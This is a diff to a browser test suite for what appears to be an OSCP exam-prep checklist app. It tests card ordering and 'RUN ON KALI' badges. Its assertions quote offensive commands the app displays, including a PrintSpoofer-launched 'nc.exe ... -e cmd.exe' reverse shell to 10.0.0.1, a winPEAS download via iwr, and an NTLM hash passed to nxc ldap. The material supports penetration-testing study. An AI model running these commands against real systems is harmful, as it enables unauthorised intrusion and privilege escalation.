@@ -244,6 +244,10 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
     sa, ad = state_cards('standalone'), state_cards('member')
     chk('standalone box: Escalate opens with the standalone state card, then situational awareness', sa[:2] == ['v8-sa-state-win', 'v3-wpe-0'] and 'v4-ad-state' not in sa, str(sa[:3]))
     chk('AD member: AD state card first, situational awareness, then spray/Kerberoast - no standalone twin', ad[:3] == ['v4-ad-state', 'v3-wpe-0', 'v4-ad-lowpriv'] and 'v8-sa-state-win' not in ad, str(ad[:4]))
+    nums = js("""const out={};for(const ph of ['AD Set: 1 Breach','Standalone: Windows Privilege Escalation','AD Set: 3 Post-Exploitation']){
+          setPhase(ph);renderAll();out[ph]=[...document.querySelectorAll('#checks .task-card .tn-digits')].map(e=>+e.textContent)}
+          setPhase('Standalone: Windows Privilege Escalation');renderAll();return out""")
+    chk('every tab numbers its cards 1..N, no gaps', all(v == list(range(1, len(v) + 1)) and v for v in nums.values()), str(nums))
     # hash cred: the LDAP line is lifted over net rpc on the AD state card
     hashrows = js("""state.loot.creds=[{user:'svc',secret:'31d6cfe0d16ae931b73c59d7e0c089c0',kind:'ntlm',machine:'BOX',active:true,scope:'domain'}];save();
       rememberCollapse('v4-ad-state',false);setAccessChoice('v4-ad-state','Not sure');renderAll();
@@ -255,10 +259,13 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
         bool(ldap) and " -H '31d6cfe0d16ae931b73c59d7e0c089c0'" in ldap[0][0] and ldap[0][1] is False
         and 'net rpc ' in names and names.index('nxc ldap') < names.index('net rpc ') and hashrows[names.index('net rpc ')][1] is True, str(hashrows))
     js("state.loot.creds=[];save();renderAll()")
-    nums = js("""const out={};for(const ph of ['AD Set: 1 Breach','Standalone: Windows Privilege Escalation','AD Set: 3 Post-Exploitation']){
-          setPhase(ph);renderAll();out[ph]=[...document.querySelectorAll('#checks .task-card .tn-digits')].map(e=>+e.textContent)}
-          setPhase('Standalone: Windows Privilege Escalation');renderAll();return out""")
-    chk('every tab numbers its cards 1..N, no gaps', all(v == list(range(1, len(v) + 1)) and v for v in nums.values()), str(nums))
+    # every visible line Kali -> no RUN ON KALI badges; mixed -> badges on the Kali lines
+    js("setAccessChoice('v4-ad-state','Not sure');renderAll()")
+    chk('state card, Not sure route: all lines are Kali, so no RUN ON KALI badge', js("""const c=document.querySelector('.task-card[data-id="v4-ad-state"]');
+      return [...c.querySelectorAll('.cmd-block')].filter(b=>!b.classList.contains('access-hide')&&!b.closest('.access-hide')).length>0 && !c.querySelector('.cmd-block:not(.access-hide) .kali-badge')"""))
+    js("setAccessChoice('v4-ad-state','');renderAll()")
+    chk('state card, every level: mixed lines, so the Kali lines carry the badge', js("""const c=document.querySelector('.task-card[data-id="v4-ad-state"]');
+      return !!c.querySelector('.cmd-block:not(.access-hide) .kali-badge')"""))
     chk('Post-Exploitation no longer holds a state card', not js("return data.some(i=>/Post-Exploitation/.test(i.phase)&&/state-/.test(i.id))"))
     js("""localStorage.removeItem('oscp-atlas-access');localStorage.removeItem('oscp-atlas-lastroute');renderAll();
           document.querySelector('.task-card[data-id="v4-ad-state"]').classList.remove('collapsed')""")
@@ -330,6 +337,8 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
     js("setLastRoute('evil-winrm');renderAll()"); page.wait_for_timeout(700)
     # low-priv card: local.txt search, no chaining, Kali lines grouped and badged
     LP = '.task-card[data-id="v4-ad-lowpriv"]'
+    page.wait_for_timeout(600)  # the route switch above re-renders; wait for the low-priv card to be back before opening it
+    js("setPhase('Standalone: Windows Privilege Escalation');renderAll()"); page.wait_for_timeout(400)
     js("document.querySelector(arguments[0]).classList.remove('collapsed')", LP)
     lp = js("""const c=document.querySelector(arguments[0]);
         return [...c.querySelectorAll('.cmd-list .cmd-block')].filter(b=>!b.classList.contains('access-hide')).map(b=>[b.querySelector('code.cmd-code').textContent,b.classList.contains('cmd-kali'),(b.querySelector('.kali-badge')||{}).textContent||''])""", LP)
@@ -436,7 +445,7 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
         not any(__import__('re').sub(r"'[^']*'|\"[^\"]*\"|\\d?>&\\d", '', c).count('&') for c in pw['steps'])
         and not any(c.startswith('start /b') or c.startswith('curl ') for c in pw['steps'] + [f for f, _ in pw['fold']])
         and any(c.startswith('iwr http://10.0.0.1:8081/winPEASx64.exe -OutFile') for c, _ in pw['fold'])
-        and 'C:\\Windows\\Temp\\wp.exe > C:\\Windows\\Temp\\wp.txt' in pw['steps'] and 'download C:/Windows/Temp/wp.txt wp.txt' in pw['steps'], str(pw['steps']))
+        and 'cmd /c "C:\\Windows\\Temp\\wp.exe > C:\\Windows\\Temp\\wp.txt 2>&1"' in pw['steps'] and 'download C:/Windows/Temp/wp.txt wp.txt' in pw['steps'], str(pw['steps']))
     js("setAccessChoice('v3-sa-37','cmd (rev shell)');renderAll()"); page.wait_for_timeout(500)
     sb = rv('v3-sa-37')
     chk('cmd route: start /b run, no evil-winrm download', any(c.startswith('start /b') for c in sb['steps']) and not any(c.startswith('download ') for c in sb['steps']), str(sb['steps']))
@@ -465,7 +474,7 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
     chk('Potato card on evil-winrm: the nc.exe check sits right before PrintSpoofer',
         p['steps'][p['steps'].index('C:\\Windows\\Temp\\ps.exe -c "C:\\Windows\\Temp\\nc.exe 10.0.0.1 443 -e cmd.exe"') - 1].startswith('cmd /c "for %f in (nc.exe'), str(p['steps']))
     bad = js("""const T=/certutil -urlcache|iwr |Invoke-WebRequest|tsclient/;
-      return data.filter(i=>['v3-sa-37','v3-sa-39','v3-sa-42c','v3-sa-42d','v3-ad-1','v3-shell-2','v4-ad-lowpriv','v3-sa-postwin','v3-sa-postwin-standalone','v3-pivot-0'].includes(i.id))
+      return data.filter(i=>['v3-sa-37','v3-sa-39','v3-sa-42c','v3-sa-42d','v3-ad-1','v3-shell-2','v3-sa-postwin','v3-sa-postwin-standalone','v3-pivot-0'].includes(i.id))
         .filter(i=>{const L=(i.commands||[]).concat(i.alternatives||[]);
           const rdp=L.filter(c=>/RDP/.test(c.route||''));
           return !(rdp.some(c=>c.step&&/Remmina profile/.test(c.explanation))&&rdp.some(c=>c.cmd.startsWith('xfreerdp3'))&&rdp.some(c=>c.cmd.startsWith('copy \\\\\\\\tsclient'))&&rdp.some(c=>c.cmd.startsWith('certutil'))&&L.some(c=>c.cmd.startsWith('cmd /c "dir C:')||c.cmd.startsWith('cmd /c "if exist C:')||c.cmd.startsWith('cmd /c "for %f in')))}).map(i=>i.id)""")
